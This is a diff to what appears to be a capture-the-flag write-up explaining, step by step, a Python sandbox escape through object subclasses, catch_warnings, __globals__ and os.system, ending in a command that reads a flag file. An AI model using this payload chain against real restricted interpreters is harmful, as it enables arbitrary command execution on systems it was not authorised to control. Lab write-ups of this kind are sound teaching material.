@@ -46,7 +46,7 @@ From a security perspective, this demonstrates that restricting direct access to
 
 ## Step 2
 
-list(map(lambda x: x.__name__, ().__class__.__base__.__subclasses__())).index('catch_warnings')
+`list(map(lambda x: x.__name__, ().__class__.__base__.__subclasses__())).index('catch_warnings')`
 
 1. `lambda x: x.__name__` creates an anonymous function that returns the name of its argument.
 2. `map()` applies that function to every element of `classes`.
@@ -55,10 +55,10 @@ list(map(lambda x: x.__name__, ().__class__.__base__.__subclasses__())).index('c
 
 ## Step 3
 
-().__class__.__base__.__subclasses__()[165].__init__.__globals__.keys()
+`().__class__.__base__.__subclasses__()[165].__init__.__globals__.keys()`
 
-1. __init__ - class initialisation method
-2. __globals__ - global names dictionary, which is available for __init__ method
+1. `__init__` - class initialisation method
+2. `__globals__` - global names dictionary, which is available for `__init__` method
 3. .keys() - shows the keys of the dictionary
 
 ### Findings
@@ -67,7 +67,7 @@ Among other keys we see 'sys', which gives us an idea to explore sys.modules, wh
 
 ## Step 4
 
-().__class__.__base__.__subclasses__()[165].__init__.__globals__['sys'].modules['os'].system('cat /home/flag07/.flag')
+`().__class__.__base__.__subclasses__()[165].__init__.__globals__['sys'].modules['os'].system('cat /home/flag07/.flag')`
 
 1. ['sys'] — getting the sys module
 2. .modules['os'] — retrieving the already loaded os module
